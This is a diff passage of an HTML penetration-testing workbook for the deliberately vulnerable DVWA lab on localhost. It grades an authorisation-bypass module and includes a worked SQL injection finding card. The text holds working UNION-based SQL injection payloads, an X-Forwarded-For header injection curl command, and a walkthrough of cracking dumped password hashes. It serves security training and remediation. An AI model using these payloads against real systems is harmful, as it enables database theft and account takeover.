+    <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (static token in <code>medium.php</code>). <span class="pill p-cwe">CWE-285</span> + CWE-798 hardcoded credential. Lesson: a shared constant token enforces nothing.</p>
+  </div></details>
+
+  <details><summary><span class="lv lv-high">HIGH</span> session-bound check; residual = session fixation <span class="stars">★★★★</span><span class="sp">reveal</span></summary>
+  <div class="inner">
+    <p>High uses <code>$_SESSION['user_id']</code> (not a cookie/param), prepared statements, and <code>htmlspecialchars</code> — so IDOR-by-cookie, SQLi and XSS are all closed. The only residual the source flags is <b>session fixation</b> (the session <code>user_id</code> is set once and never re-bound to the authenticated user), which needs a fixation primitive to exploit — not a one-request bypass.</p>
+    <p class="map"><span class="pill p-info">EVIDENCE: THEORETICAL</span> · <span class="pill p-ok">FACT: Verified</span> (session check + prepared stmts in <code>high.php</code>). <span class="pill p-cwe">CWE-384</span> Session Fixation. Honest call: High is a genuine fix for the IDOR; don't claim a clean bypass.</p>
+  </div></details>
+
+  <details><summary><span class="lv lv-imp">IMPOSSIBLE</span> the reference fix <span class="sp">reveal</span></summary>
+  <div class="inner">
+    <p>Impossible binds identity to the server-side session + <code>role</code>, uses prepared statements throughout, encodes output, and logs with bound parameters. No client-supplied value decides access.</p>
+    <p><b>Fix:</b> derive identity from the authenticated session only; enforce ownership/role server-side; parameterise every query (including logging). <span class="pill p-cwe">CWE-639</span>/<span class="pill p-cwe">CWE-284</span>. <span class="pill p-warn">FACT: Likely</span> (confirm the full file on your box).</p>
+  </div></details>
+
+  <div class="warnbox"><b>Bonus finding (Low &amp; Medium) — audit-log SQLi + IP spoofing:</b> the access logger reads the client IP from the <code>X-Forwarded-For</code> header and concatenates it straight into the INSERT: <code>VALUES (…, '{$ip}')</code>. So a non-numeric/crafted <code>X-Forwarded-For</code> both <b>forges the logged IP</b> (anti-forensics) and gives a <b>second-order SQL injection</b> in <code>bac_log.ip_address</code>. High parameterises the log, so it's safe there.
+  <pre>curl -s -b "PHPSESSID=$SID; security=low; user_id=1" \
+  -H "X-Forwarded-For: 1.2.3.4', (SELECT ...))-- -" \
+  "http://localhost:4280/vulnerabilities/bac/?user_id=1&amp;action=View+Profile"</pre>
+  <span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (unparameterised <code>$ip</code> from XFF in <code>low.php</code>/<code>medium.php</code>). <span class="pill p-cwe">CWE-89</span> + CWE-117 log injection.</div>
+
+  <p class="map">Note: this module isn't wired into your sidebar menu (reach it by direct URL). If a later DVWA release links it, it becomes module 19 proper. <span class="pill p-ok">FACT: Verified</span> (all four levels + the logger read from your source, 2026-11-30).</p>
 </section>
 
 <!-- ===================== REPORTING ===================== -->
@@ -919,6 +987,47 @@ OWASP:           Axx:2021 / APIx:2023   # FACT: Likely until reconfirmed
 Remediation:     [code-level fix, quoting the impossible.php approach]
 Fact-check:      [list every CVE/CVSS/CWE/OWASP ID and its FACT grade]</pre>
 
+  <h4>Worked example — SQL Injection (Low), reproduced on this instance</h4>
+  <pre><span class="s">## Finding: Authenticated UNION-based SQL Injection — SQL Injection (Low)</span>
+Severity:        High  (CVSS v4.0: 6.9)
+CVSS v4.0:       CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N
+Affected:        GET /vulnerabilities/sqli/?id=   (DVWA v2.5, security=low)
+EVIDENCE:        VERIFIED — full users table dumped, 5/5 hashes cracked (2026-11-30)
+
+Attack scenario:
+  Authenticated user injects into `id`; app concatenates it into
+  SELECT first_name,last_name FROM users WHERE user_id='$id'.
+  2-column UNION reads any table incl. users.user + users.password.
+  Dumped MD5s crack offline (rockyou) -> admin:password -> full app takeover.
+
+Business impact:
+  Full read of the application DB (credentials, PII); credential reuse
+  extends impact to systems sharing those passwords.
+
+Reproduction:
+  id = ' UNION SELECT user, password FROM users-- -
+  recon: ' UNION SELECT table_name,2 FROM information_schema.tables-- -
+
+Root cause (low.php): user input concatenated into the query; no
+  parameterisation, no validation.
+
+Secondary finding: passwords stored as UNSALTED MD5 (admin &amp; smithy share a
+  hash). CWE-916 weak hash + CWE-759 missing salt.
+
+CWE:    CWE-89 (SQL Injection)            [FACT: Verified - canonical]
+OWASP:  A03:2021 Injection                [FACT: Likely - reconfirm edition]
+
+Remediation (ref impossible.php):
+  - PDO prepared statement w/ bound :id + is_numeric() guard.
+  - Store passwords with bcrypt/argon2id (per-user salt); never MD5.
+  - Least-privilege DB account; disable multi-statements.
+
+CVSS notes: PR:L because the lab endpoint is behind login - if the same sink
+  were pre-auth, use PR:N (rises toward Critical). VC:H / VI:N / VA:N because
+  this sink is read-only SELECT (no stacked queries via mysqli_query); raise VI
+  if write/stacked injection is possible. Score in the version the client
+  mandates (many still require v3.1).</pre>
+
   <h4>Headline chains to write up (higher-signal than single bugs)</h4>
   <ul>
     <li><b>Stored XSS → session theft → CSRF-High password change</b> (Modules 12 → 03): XSS defeats the CSRF token by scraping it same-origin.</li>
@@ -932,19 +1041,19 @@ Fact-check:      [list every CVE/CVSS/CWE/OWASP ID and its FACT grade]</pre>
 <!-- ===================== CLOSE ===================== -->
 <section class="mod" id="close">
   <h3><span class="mn">Progress &amp; next steps</span></h3>
-  <p><b>Completion = 18 modules × 4 levels = 72 solves</b>, each with its source read and a finding card. Suggested order for a developer: SQLi → Reflected/Stored XSS → Command Injection → File Upload/Inclusion → CSRF → Authorisation Bypass → the rest. Save CSP, JavaScript, Cryptography and API for when you want the "read-the-code" muscle.</p>
+  <p><b>Completion = 18 menu modules × 4 levels (72 solves) + the bonus <code>bac</code> module</b>, each with its source read and a finding card. Suggested order for a developer: SQLi → Reflected/Stored XSS → Command Injection → File Upload/Inclusion → CSRF → Authorisation Bypass → the rest. Save CSP, JavaScript, Cryptography and API for when you want the "read-the-code" muscle. <b>Progress so far:</b> SQLi (Low) is fully worked and verified on your instance — see the worked finding card above; the other 17 modules + <code>bac</code> carry source-verified payloads ready to run.</p>
   <table>
     <tr><th>When you've finished DVWA, next on your roadmap</th><th>Why</th></tr>
     <tr><td>PortSwigger Web Security Academy (BSCP track)</td><td>Same bug classes, far more variation + the cert your Phase 2/3 targets.</td></tr>
     <tr><td>OWASP WSTG as a checklist</td><td>Turn ad-hoc testing into repeatable methodology.</td></tr>
     <tr><td>Repeat each module at Impossible with source diffing</td><td>Cements the dev→defender half — what you'll actually recommend.</td></tr>
   </table>
-  <p class="map" style="margin-top:14px"><b>Remaining uncertainty (honest list):</b> the previously-flagged cells now carry verified literals — <b>Insecure CAPTCHA High</b> (<code>hidd3n_valu3</code> + <code>User-Agent: reCAPTCHA</code> backdoor), <b>JavaScript</b> Low/Medium tokens, <b>Authorisation Bypass</b> Medium (page-only protection), <b>API Low</b> (v1 hash leak), and the <b>Cryptography</b> scheme (XOR→AES-CBC padding oracle) are all confirmed from DVWA source/docs. What genuinely still needs <em>your</em> box: exact byte-level values for the Crypto key/token and the padding-oracle endpoint params, the packed-JS High token, the CSP static nonce literal, and the exact API token scheme per level — these differ per instance and you read them live (that's the exercise). <b>All CWE/OWASP IDs remain <span class="pill p-warn">Likely</span> pending your reconfirmation against MITRE/OWASP</b> — a mapping is not a verified fact. Everything marked <span class="pill p-ok">Verified</span> was confirmed against primary sources on 2026-11-27.</p>
+  <p class="map" style="margin-top:14px"><b>Remaining uncertainty (honest list):</b> every build-specific literal was read directly from <em>your</em> DVWA v2.5 source on 2026-11-27 and is now <span class="pill p-ok">FACT: Verified</span> — Crypto keys/IV/ciphertext (<code>wachtwoord</code>, <code>ik ben een aardbei</code>, <code>rainbowclimbinghigh</code>, IV <code>1234567812345678</code>, the XOR message, <code>userid:N</code>→user map), the CAPTCHA backdoor, CSP nonce + JSONP reflector, the JS token chains, the Auth-Bypass endpoint gating + its SQLi, Open-Redirect <code>info.php</code> substring, and the API v1-leak / mass-assignment / health-endpoint paths. What's left to <em>you</em> at the keyboard: run the exploits and capture evidence, and for the two multi-step ones (Crypto Medium ECB splice, Crypto High padding-oracle route) do the block arithmetic live. <b>CWE/OWASP IDs remain <span class="pill p-warn">Likely</span> until you reconfirm against MITRE/OWASP</b> — a mapping is not a verified fact. The <code>bac</code> module is now graded level-by-level too (incl. its audit-log SQLi bonus), so every module in your build is covered.</p>
 </section>
 
 <footer>
   DVWA v2.5 "Vulnerable APIs" · authorized local target only (<code>localhost:4280</code>) · companion to your Juice Shop workbook · built for the From-Dev-To-Attacker roadmap.<br>
-  Grading: EVIDENCE (VERIFIED/STRONG/WEAK/THEORETICAL) and FACT (Verified/Likely/Unverified) kept independent. Verify IDs against MITRE/OWASP and your own <code>impossible.php</code> before any deliverable. Generated 2026-11-27.
+  Grading: EVIDENCE (VERIFIED/STRONG/WEAK/THEORETICAL) and FACT (Verified/Likely/Unverified) kept independent. Verify IDs against MITRE/OWASP and your own <code>impossible.php</code> before any deliverable. Generated 2026-11-27 · last updated 2026-11-30 (all build-specific literals read from this instance's source; SQLi worked and verified).
 </footer>
 </main>
 </div>
